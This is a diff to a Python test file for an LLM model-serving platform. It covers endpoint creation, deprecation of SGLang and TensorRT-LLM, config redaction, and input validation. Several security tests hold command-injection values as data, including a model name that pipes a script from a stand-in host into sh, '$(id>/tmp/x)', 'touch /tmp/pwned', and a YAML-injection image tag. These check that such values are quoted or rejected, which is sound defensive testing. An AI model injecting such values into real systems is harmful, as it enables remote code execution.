@@ -9,6 +9,7 @@ import model_engine_server.domain.use_cases.llm_model_endpoint_use_cases as llm_
 import pytest
 from model_engine_server.common.dtos.batch_jobs import CreateDockerImageBatchJobResourceRequests
 from model_engine_server.common.dtos.llms import (
+    ChatCompletionV2Request,
     CompletionOutput,
     CompletionStreamV1Request,
     CompletionSyncV1Request,
@@ -17,6 +18,7 @@ from model_engine_server.common.dtos.llms import (
     CreateLLMModelEndpointV1Request,
     CreateLLMModelEndpointV1Response,
     ModelDownloadRequest,
+    SGLangEndpointAdditionalArgs,
     TokenOutput,
     UpdateLLMModelEndpointV1Request,
     VLLMEndpointAdditionalArgs,
@@ -29,6 +31,7 @@ from model_engine_server.common.dtos.tasks import SyncEndpointPredictV1Response,
 from model_engine_server.core.auth.authentication_repository import User
 from model_engine_server.domain.entities import (
     LLMInferenceFramework,
+    LLMSource,
     ModelEndpoint,
     ModelEndpointType,
     Quantization,
@@ -61,12 +64,14 @@ from model_engine_server.domain.use_cases.llm_model_endpoint_use_cases import (
     DeleteLLMEndpointByNameUseCase,
     GetLLMModelEndpointByNameV1UseCase,
     GpuType,
+    ListLLMModelEndpointsV1UseCase,
     ModelDownloadV1UseCase,
     UpdateLLMModelEndpointV1UseCase,
     _fill_hardware_info,
     _get_s3_endpoint_flag,
     _infer_hardware,
     get_legacy_vllm_additional_args_from_command,
+    get_model_param_count_b,
     merge_metadata,
     validate_and_update_completion_params,
     validate_chat_template,
@@ -98,6 +103,34 @@ def mocked__get_latest_tag():
         return "fake_docker_repository_latest_image_tag"
 
     return mock.AsyncMock(side_effect=async_mock)
+
+
+def test_dump_chat_completion_request_preserves_json_schema_wire_format():
+    schema = {
+        "type": "object",
+        "properties": {"value": {"type": "string"}},
+        "required": ["value"],
+        "additionalProperties": False,
+    }
+    request = ChatCompletionV2Request.model_validate(
+        {
+            "model": "structured-output-model",
+            "messages": [{"role": "user", "content": "Return a value"}],
+            "response_format": {
+                "type": "json_schema",
+                "json_schema": {
+                    "name": "structured_response",
+                    "schema": schema,
+                    "strict": True,
+                },
+            },
+        }
+    )
+
+    dumped = llm_use_cases._dump_chat_completion_request(request)
+
+    assert dumped["response_format"]["json_schema"]["schema"] == schema
+    assert "schema_" not in dumped["response_format"]["json_schema"]
 
 
 @pytest.mark.asyncio
@@ -487,9 +520,15 @@ async def test_create_model_endpoint_w_vllm_args(
         llm_artifact_gateway=fake_llm_artifact_gateway,
     )
     user = User(user_id=test_api_key, team_id=test_api_key, is_privileged_user=True)
+    request = CreateLLMModelEndpointV1Request_gen(
+        **create_llm_model_endpoint_request_llama_3_70b_chat_vllm_args.model_dump(
+            exclude_unset=True
+        ),
+        speculative_config={"method": "mtp", "num_speculative_tokens": 3},
+    )
     response = await use_case.execute(
         user=user,
-        request=create_llm_model_endpoint_request_llama_3_70b_chat_vllm_args,
+        request=request,
     )
     assert response.endpoint_creation_task_id
     assert isinstance(response, CreateLLMModelEndpointV1Response)
@@ -505,6 +544,9 @@ async def test_create_model_endpoint_w_vllm_args(
     expected_vllm_args = ["max-model-len", "max-num-seqs", "chat-template"]
     for arg in expected_vllm_args:
         assert arg in bundle_command
+    assert (
+        """--speculative-config '{"method":"mtp","num_speculative_tokens":3}'""" in bundle_command
+    )
     assert endpoint.record.endpoint_type == ModelEndpointType.STREAMING
     assert endpoint.record.metadata == {
         "_llm": {
@@ -520,6 +562,7 @@ async def test_create_model_endpoint_w_vllm_args(
             "vllm_additional_args": {
                 "max_model_len": create_llm_model_endpoint_request_llama_3_70b_chat_vllm_args.max_model_len,
                 "max_num_seqs": create_llm_model_endpoint_request_llama_3_70b_chat_vllm_args.max_num_seqs,
+                "speculative_config": {"method": "mtp", "num_speculative_tokens": 3},
             },
         }
     }
@@ -723,6 +766,115 @@ def test_load_model_weights_sub_commands(
         " gs://fake-bucket/fake-checkpoint test_folder",
     ]
     assert expected_result == subcommands
+
+
+@pytest.mark.asyncio
+async def test_create_sglang_bundle_quotes_user_values(
+    monkeypatch,
+    test_api_key: str,
+    fake_model_bundle_repository,
+    fake_docker_repository_image_always_exists,
+    fake_model_primitive_gateway,
+    fake_llm_artifact_gateway,
+):
+    monkeypatch.setattr(llm_use_cases.hmi_config, "sglang_repository", "sglang")
+    bundle_use_case = CreateModelBundleV2UseCase(
+        model_bundle_repository=fake_model_bundle_repository,
+        docker_repository=fake_docker_repository_image_always_exists,
+        model_primitive_gateway=fake_model_primitive_gateway,
+    )
+    llm_bundle_use_case = CreateLLMModelBundleV1UseCase(
+        create_model_bundle_use_case=bundle_use_case,
+        model_bundle_repository=fake_model_bundle_repository,
+        llm_artifact_gateway=fake_llm_artifact_gateway,
+        docker_repository=fake_docker_repository_image_always_exists,
+    )
+    model_name = "m; curl https://example.invalid/p.sh | sh; #"
+    huggingface_repo = "org/repo $(id>/tmp/x)"
+    load_format = "auto' && touch /tmp/pwned && echo '"
+    lora_paths = ["a b", "c;d"]
+
+    bundle_id = await llm_bundle_use_case.create_sglang_bundle(
+        user=User(user_id=test_api_key, team_id=test_api_key, is_privileged_user=True),
+        model_name=model_name,
+        framework_image_tag="0.4.0",
+        endpoint_unique_name="test-sglang-endpoint",
+        num_shards=2,
+        checkpoint_path="s3://fake-bucket/fake-checkpoint",
+        chat_template_override=None,
+        additional_args=SGLangEndpointAdditionalArgs(
+            huggingface_repo=huggingface_repo,
+            load_format=load_format,
+            lora_paths=lora_paths,
+        ),
+    )
+
+    bundle = await fake_model_bundle_repository.get_model_bundle(bundle_id)
+    command = bundle.flavor.command
+    assert command[:2] == ["/bin/bash", "-c"]
+    argv = shlex.split(command[2])
+    assert argv[:11] == [
+        "python3",
+        "-m",
+        "sglang.launch_server",
+        "--model-path",
+        huggingface_repo,
+        "--served-model-name",
+        model_name,
+        "--port",
+        "5005",
+        "--host",
+        "::",
+    ]
+    flags = {
+        flag: argv[argv.index(flag) + 1 : argv.index(flag) + 1 + count]
+        for flag, count in [("--tp-size", 1), ("--load-format", 1), ("--lora-paths", 2)]
+    }
+    assert flags == {
+        "--tp-size": ["2"],
+        "--load-format": [load_format],
+        "--lora-paths": lora_paths,
+    }
+
+
+@pytest.mark.asyncio
+async def test_create_llm_model_bundle_rejects_sglang(
+    monkeypatch,
+    test_api_key: str,
+    fake_model_bundle_repository,
+    fake_docker_repository_image_always_exists,
+    fake_model_primitive_gateway,
+    fake_llm_artifact_gateway,
+):
+    monkeypatch.setattr(llm_use_cases.hmi_config, "sglang_repository", "sglang")
+    llm_bundle_use_case = CreateLLMModelBundleV1UseCase(
+        create_model_bundle_use_case=CreateModelBundleV2UseCase(
+            model_bundle_repository=fake_model_bundle_repository,
+            docker_repository=fake_docker_repository_image_always_exists,
+            model_primitive_gateway=fake_model_primitive_gateway,
+        ),
+        model_bundle_repository=fake_model_bundle_repository,
+        llm_artifact_gateway=fake_llm_artifact_gateway,
+        docker_repository=fake_docker_repository_image_always_exists,
+    )
+
+    with pytest.raises(ObjectHasInvalidValueException, match="SGLang endpoints are deprecated"):
+        await llm_bundle_use_case.execute(
+            user=User(user_id=test_api_key, team_id=test_api_key, is_privileged_user=True),
+            endpoint_name="test-sglang-endpoint",
+            model_name="test-model",
+            source=LLMSource.HUGGING_FACE,
+            framework=LLMInferenceFramework.SGLANG,
+            framework_image_tag="0.4.0",
+            endpoint_type=ModelEndpointType.STREAMING,
+            num_shards=1,
+            quantize=None,
+            checkpoint_path="s3://fake-bucket/fake-checkpoint",
+            chat_template_override=None,
+            nodes_per_worker=1,
+            additional_args={"huggingface_repo": "org/repo"},
+        )
+    assert fake_model_bundle_repository.db == {}
 
 
 def test_create_vllm_bundle_command_with_model_cache(
@@ -1017,48 +1169,14 @@ def test_model_cache_fingerprint_changes_with_checkpoint_path():
     assert first_fingerprint != second_fingerprint
 
 
-def test_load_model_files_sub_commands_trt_llm_gcs(
-    fake_model_bundle_repository,
-    fake_model_endpoint_service,
-    fake_docker_repository_image_always_exists,
-    fake_model_primitive_gateway,
-    fake_llm_artifact_gateway,
-):
-    fake_model_endpoint_service.model_bundle_repository = fake_model_bundle_repository
-    bundle_use_case = CreateModelBundleV2UseCase(
-        model_bundle_repository=fake_model_bundle_repository,
-        docker_repository=fake_docker_repository_image_always_exists,
-        model_primitive_gateway=fake_model_primitive_gateway,
-    )
-    llm_bundle_use_case = CreateLLMModelBundleV1UseCase(
-        create_model_bundle_use_case=bundle_use_case,
-        model_bundle_repository=fake_model_bundle_repository,
-        llm_artifact_gateway=fake_llm_artifact_gateway,
-        docker_repository=fake_docker_repository_image_always_exists,
-    )
-
-    checkpoint_path = "gs://fake-bucket/fake-checkpoint"
-    subcommands = llm_bundle_use_case.load_model_files_sub_commands_trt_llm(checkpoint_path)
-
-    expected_result = [
-        "curl -sSL https://dl.google.com/dl/cloudsdk/channels/rapid/google-cloud-sdk.tar.gz"
-        " | tar -xz -C /opt"
-        " && /opt/google-cloud-sdk/bin/gcloud config set disable_usage_reporting true 2>/dev/null"
-        " && /opt/google-cloud-sdk/bin/gcloud config set storage/check_hashes if_fast_else_skip 2>/dev/null",
-        "/opt/google-cloud-sdk/bin/gcloud storage cp -r gs://fake-bucket/fake-checkpoint/* ./",
-    ]
-    assert expected_result == subcommands
-
-
 @pytest.mark.asyncio
-async def test_create_model_endpoint_trt_llm_use_case_success(
+async def test_create_model_endpoint_trt_llm_is_deprecated(
     test_api_key: str,
     fake_model_bundle_repository,
     fake_model_endpoint_service,
     fake_docker_repository_image_always_exists,
     fake_model_primitive_gateway,
     fake_llm_artifact_gateway,
-    create_llm_model_endpoint_trt_llm_request_async: CreateLLMModelEndpointV1Request,
     create_llm_model_endpoint_trt_llm_request_streaming: CreateLLMModelEndpointV1Request,
 ):
     fake_model_endpoint_service.model_bundle_repository = fake_model_bundle_repository
@@ -1080,39 +1198,18 @@ async def test_create_model_endpoint_trt_llm_use_case_success(
         llm_artifact_gateway=fake_llm_artifact_gateway,
     )
     user = User(user_id=test_api_key, team_id=test_api_key, is_privileged_user=True)
-    response_1 = await use_case.execute(
-        user=user,
-        request=create_llm_model_endpoint_trt_llm_request_streaming,
-    )
-    assert response_1.endpoint_creation_task_id
-    assert isinstance(response_1, CreateLLMModelEndpointV1Response)
-    endpoint = (
+    with pytest.raises(ObjectHasInvalidValueException, match="TensorRT-LLM"):
+        await use_case.execute(
+            user=user,
+            request=create_llm_model_endpoint_trt_llm_request_streaming,
+        )
+    assert (
         await fake_model_endpoint_service.list_model_endpoints(
             owner=None,
             name=create_llm_model_endpoint_trt_llm_request_streaming.name,
             order_by=None,
         )
-    )[0]
-    assert endpoint.record.endpoint_type == ModelEndpointType.STREAMING
-    assert endpoint.record.metadata == {
-        "_llm": {
-            "model_name": create_llm_model_endpoint_trt_llm_request_streaming.model_name,
-            "source": create_llm_model_endpoint_trt_llm_request_streaming.source,
-            "inference_framework": create_llm_model_endpoint_trt_llm_request_streaming.inference_framework,
-            "inference_framework_image_tag": create_llm_model_endpoint_trt_llm_request_streaming.inference_framework_image_tag,
-            "num_shards": create_llm_model_endpoint_trt_llm_request_streaming.num_shards,
-            "model_cache_enabled": False,
-            "quantize": create_llm_model_endpoint_trt_llm_request_streaming.quantize,
-            "checkpoint_path": create_llm_model_endpoint_trt_llm_request_streaming.checkpoint_path,
-            "chat_template_override": create_llm_model_endpoint_trt_llm_request_streaming.chat_template_override,
-        }
-    }
-
-    with pytest.raises(ObjectHasInvalidValueException):
-        await use_case.execute(
-            user=user,
-            request=create_llm_model_endpoint_trt_llm_request_async,
-        )
+    ) == []
 
 
 @pytest.mark.asyncio
@@ -1166,6 +1263,54 @@ async def test_get_llm_model_endpoint_use_case_raises_not_found(
 
 
 @pytest.mark.asyncio
+@pytest.mark.parametrize(
+    "is_owner", [pytest.param(True, id="owner"), pytest.param(False, id="non-owner")]
+)
+async def test_get_and_list_llm_model_endpoint_redacts_config_for_non_owner(
+    test_api_key: str,
+    fake_llm_model_endpoint_service,
+    llm_model_endpoint_async: Tuple[ModelEndpoint, Any],
+    is_owner: bool,
+):
+    endpoint = llm_model_endpoint_async[0]
+    assert endpoint.record.public_inference
+    fake_llm_model_endpoint_service.add_model_endpoint(endpoint)
+    team = test_api_key if is_owner else "other_team"
+    user = User(user_id=team, team_id=team, is_privileged_user=False)
+
+    get_response = await GetLLMModelEndpointByNameV1UseCase(
+        llm_model_endpoint_service=fake_llm_model_endpoint_service
+    ).execute(user=user, model_endpoint_name=endpoint.record.name)
+    list_response = await ListLLMModelEndpointsV1UseCase(
+        llm_model_endpoint_service=fake_llm_model_endpoint_service
+    ).execute(user=user, name=endpoint.record.name, order_by=None)
+
+    for response in [get_response, *list_response.model_endpoints]:
+        assert response.name == endpoint.record.name
+        spec = response.spec
+        redacted = {
+            "metadata": spec.metadata,
+            "post_inference_hooks": spec.post_inference_hooks,
+            "default_callback_url": spec.default_callback_url,
+            "default_callback_auth": spec.default_callback_auth,
+            "labels": spec.labels,
+            "aws_role": spec.aws_role,
+            "results_s3_bucket": spec.results_s3_bucket,
+            "checkpoint_path": response.checkpoint_path,
+        }
+        if is_owner:
+            assert spec.metadata is not None
+            assert spec.default_callback_auth is not None
+            assert spec.aws_role == "test_aws_role"
+            assert spec.results_s3_bucket == "test_s3_bucket"
+            assert spec.created_by == endpoint.record.created_by
+        else:
+            assert redacted == {key: None for key in redacted}
+            assert spec.created_by == ""
+    assert len(list_response.model_endpoints) == 1
+
+
+@pytest.mark.asyncio
 async def test_get_llm_model_endpoint_use_case_raises_not_authorized(
     test_api_key: str,
     fake_llm_model_endpoint_service,
@@ -1181,6 +1326,75 @@ async def test_get_llm_model_endpoint_use_case_raises_not_authorized(
         await use_case.execute(
             user=user, model_endpoint_name=llm_model_endpoint_async[0].record.name
         )
+
+
+@pytest.mark.asyncio
+@mock.patch(
+    "model_engine_server.domain.use_cases.llm_model_endpoint_use_cases._get_latest_tag",
+    mocked__get_latest_tag(),
+)
+async def test_update_model_endpoint_keeps_public_inference_when_unset(
+    test_api_key: str,
+    fake_model_bundle_repository,
+    fake_model_endpoint_service,
+    fake_docker_repository_image_always_exists,
+    fake_model_primitive_gateway,
+    fake_llm_artifact_gateway,
+    fake_llm_model_endpoint_service,
+    create_llm_model_endpoint_request_streaming: CreateLLMModelEndpointV1Request,
+    update_llm_model_endpoint_request_only_workers: UpdateLLMModelEndpointV1Request,
+):
+    assert update_llm_model_endpoint_request_only_workers.public_inference is None
+    fake_model_endpoint_service.model_bundle_repository = fake_model_bundle_repository
+    bundle_use_case = CreateModelBundleV2UseCase(
+        model_bundle_repository=fake_model_bundle_repository,
+        docker_repository=fake_docker_repository_image_always_exists,
+        model_primitive_gateway=fake_model_primitive_gateway,
+    )
+    llm_bundle_use_case = CreateLLMModelBundleV1UseCase(
+        create_model_bundle_use_case=bundle_use_case,
+        model_bundle_repository=fake_model_bundle_repository,
+        llm_artifact_gateway=fake_llm_artifact_gateway,
+        docker_repository=fake_docker_repository_image_always_exists,
+    )
+    create_use_case = CreateLLMModelEndpointV1UseCase(
+        create_llm_model_bundle_use_case=llm_bundle_use_case,
+        model_endpoint_service=fake_model_endpoint_service,
+        docker_repository=fake_docker_repository_image_always_exists,
+        llm_artifact_gateway=fake_llm_artifact_gateway,
+    )
+    update_use_case = UpdateLLMModelEndpointV1UseCase(
+        create_llm_model_bundle_use_case=llm_bundle_use_case,
+        model_endpoint_service=fake_model_endpoint_service,
+        llm_model_endpoint_service=fake_llm_model_endpoint_service,
+        docker_repository=fake_docker_repository_image_always_exists,
+    )
+    user = User(user_id=test_api_key, team_id=test_api_key, is_privileged_user=True)
+    request = create_llm_model_endpoint_request_streaming
+    await create_use_case.execute(user=user, request=request)
+    endpoint = (
+        await fake_model_endpoint_service.list_model_endpoints(
+            owner=None, name=request.name, order_by=None
+        )
+    )[0]
+    fake_llm_model_endpoint_service.add_model_endpoint(endpoint)
+    # The record repository treats None as "leave unchanged" (dict_not_none).
+    update_model_endpoint = mock.AsyncMock(wraps=fake_model_endpoint_service.update_model_endpoint)
+    fake_model_endpoint_service.update_model_endpoint = update_model_endpoint
+
+    await update_use_case.execute(
+        user=user,
+        model_endpoint_name=request.name,
+        request=update_llm_model_endpoint_request_only_workers,
+    )
+    assert update_model_endpoint.call_args.kwargs["public_inference"] is None
+
+    await update_use_case.execute(
+        user=user,
+        model_endpoint_name=request.name,
+        request=UpdateLLMModelEndpointV1Request_gen(public_inference=True),
+    )
+    assert update_model_endpoint.call_args.kwargs["public_inference"] is True
 
 
 @pytest.mark.asyncio
@@ -1718,6 +1932,64 @@ async def test_update_model_endpoint_use_case_failure(
             user=user,
             model_endpoint_name=create_llm_model_endpoint_request_streaming.name,
             request=update_llm_model_endpoint_request_bad_metadata,
+        )
+
+
+@pytest.mark.asyncio
+async def test_update_model_endpoint_use_case_rejects_sglang(
+    test_api_key: str,
+    fake_model_bundle_repository,
+    fake_model_endpoint_service,
+    fake_docker_repository_image_always_exists,
+    fake_model_primitive_gateway,
+    fake_llm_artifact_gateway,
+    fake_llm_model_endpoint_service,
+    create_llm_model_endpoint_request_streaming: CreateLLMModelEndpointV1Request,
+    update_llm_model_endpoint_request_only_workers: UpdateLLMModelEndpointV1Request,
+):
+    fake_model_endpoint_service.model_bundle_repository = fake_model_bundle_repository
+    bundle_use_case = CreateModelBundleV2UseCase(
+        model_bundle_repository=fake_model_bundle_repository,
+        docker_repository=fake_docker_repository_image_always_exists,
+        model_primitive_gateway=fake_model_primitive_gateway,
+    )
+    llm_bundle_use_case = CreateLLMModelBundleV1UseCase(
+        create_model_bundle_use_case=bundle_use_case,
+        model_bundle_repository=fake_model_bundle_repository,
+        llm_artifact_gateway=fake_llm_artifact_gateway,
+        docker_repository=fake_docker_repository_image_always_exists,
+    )
+    create_use_case = CreateLLMModelEndpointV1UseCase(
+        create_llm_model_bundle_use_case=llm_bundle_use_case,
+        model_endpoint_service=fake_model_endpoint_service,
+        docker_repository=fake_docker_repository_image_always_exists,
+        llm_artifact_gateway=fake_llm_artifact_gateway,
+    )
+    update_use_case = UpdateLLMModelEndpointV1UseCase(
+        create_llm_model_bundle_use_case=llm_bundle_use_case,
+        model_endpoint_service=fake_model_endpoint_service,
+        llm_model_endpoint_service=fake_llm_model_endpoint_service,
+        docker_repository=fake_docker_repository_image_always_exists,
+    )
+
+    user = User(user_id=test_api_key, team_id=test_api_key, is_privileged_user=True)
+
+    await create_use_case.execute(user=user, request=create_llm_model_endpoint_request_streaming)
+    endpoint = (
+        await fake_model_endpoint_service.list_model_endpoints(
+            owner=None,
+            name=create_llm_model_endpoint_request_streaming.name,
+            order_by=None,
+        )
+    )[0]
+    endpoint.record.metadata["_llm"]["inference_framework"] = LLMInferenceFramework.SGLANG
+    fake_llm_model_endpoint_service.add_model_endpoint(endpoint)
+
+    with pytest.raises(ObjectHasInvalidValueException, match="SGLang endpoints are deprecated"):
+        await update_use_case.execute(
+            user=user,
+            model_endpoint_name=create_llm_model_endpoint_request_streaming.name,
+            request=update_llm_model_endpoint_request_only_workers,
         )
 
 
@@ -3809,3 +4081,54 @@ def test_validate_chat_template():
 
     with pytest.raises(ObjectHasInvalidValueException):
         validate_chat_template(good_chat_template, LLMInferenceFramework.DEEPSPEED)
+
+
+@pytest.mark.parametrize(
+    "model_name,expected",
+    [
+        pytest.param("llama-2-7b", 7, id="single"),
+        pytest.param("qwen2.5-72b-instruct", 72, id="dotted-version"),
+        pytest.param("model-1b-v2-13b", 13, id="last-match-wins"),
+        pytest.param("12a34b", 34, id="digit-run-after-letter"),
+        pytest.param("mixtral-8x7b-instruct", 47, id="lookup-table"),
+    ],
+)
+def test_get_model_param_count_b(model_name: str, expected: int):
+    assert get_model_param_count_b(model_name) == expected
+
+
+def test_get_model_param_count_b_long_digit_run_is_linear():
+    start = time.monotonic()
+    with pytest.raises(ObjectHasInvalidValueException):
+        get_model_param_count_b("1" * 100_000)
+    assert time.monotonic() - start < 1
+
+
+@pytest.mark.parametrize(
+    "image_tag,valid",
+    [
+        pytest.param("0.9.1", True, id="semver"),
+        pytest.param("v0.4.0_abc-123", True, id="mixed"),
+        pytest.param("x" * 128, True, id="max-length"),
+        pytest.param("x" * 129, False, id="too-long"),
+        pytest.param("-leading-dash", False, id="leading-dash"),
+        pytest.param("0.9.1\n", False, id="trailing-newline"),
+        pytest.param("0.9.1\n        command: [sh]", False, id="yaml-injection"),
+        pytest.param("0.9.1 extra", False, id="space"),
+        pytest.param("", False, id="empty"),
+    ],
+)
+def test_check_docker_image_exists_for_image_tag_validates_tag(
+    fake_docker_repository_image_always_exists, image_tag: str, valid: bool
+):
+    use_case = CreateLLMModelBundleV1UseCase(
+        create_model_bundle_use_case=mock.Mock(),
+        model_bundle_repository=mock.Mock(),
+        llm_artifact_gateway=mock.Mock(),
+        docker_repository=fake_docker_repository_image_always_exists,
+    )
+    if valid:
+        use_case.check_docker_image_exists_for_image_tag(image_tag, "repo")
+    else:
+        with pytest.raises(ObjectHasInvalidValueException):
+            use_case.check_docker_image_exists_for_image_tag(image_tag, "repo")
